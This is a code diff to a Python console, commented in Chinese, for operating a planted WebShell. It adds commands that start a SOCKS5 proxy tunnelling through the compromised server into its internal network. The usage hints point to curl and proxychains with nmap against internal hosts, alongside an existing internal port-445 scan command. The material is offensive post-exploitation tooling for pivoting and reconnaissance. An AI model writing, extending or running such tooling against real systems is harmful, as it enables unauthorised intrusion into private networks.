@@ -25,6 +25,7 @@ class ShellConsole(cmd.Cmd):
         self.db = DatabaseClient(shell)
         self.tunnel = Tunnel(shell)
         self.cwd = "."
+        self._socks5_server = None
 
     # ---- 核心命令 ----
     def do_exec(self, arg):
@@ -129,6 +130,29 @@ class ShellConsole(cmd.Cmd):
             return print("用法: scan <子网前缀> [端口]")
         port = int(parts[1]) if len(parts) > 1 else 445
         print(self.tunnel.scan_internal_hosts(parts[0], port))
+
+    # ---- SOCKS5 代理 ----
+    def do_socks5(self, arg):
+        """socks5 [绑定地址] [端口] — 启动本地 SOCKS5 代理经 WebShell 转发内网
+
+        示例：socks5 127.0.0.1 1080
+        启动后可用 proxychains / curl --socks5 访问目标内网。
+        用 socks5-stop 停止。
+        """
+        parts = arg.split()
+        host = parts[0] if len(parts) > 0 else "127.0.0.1"
+        port = int(parts[1]) if len(parts) > 1 else 1080
+        self._socks5_server = self.tunnel.start_socks5(host, port)
+        print("[*] 已就绪，可用: curl --socks5 127.0.0.1:1080 http://内网目标/")
+        print("[*] 或: proxychains4 nmap -sT -Pn 内网目标")
+
+    def do_socks5_stop(self, arg):
+        """socks5-stop — 停止 SOCKS5 代理"""
+        if self._socks5_server:
+            self._socks5_server.stop()
+            self._socks5_server = None
+        else:
+            print("[!] SOCKS5 代理未运行")
 
     # ---- 控制 ----
     def do_exit(self, arg):
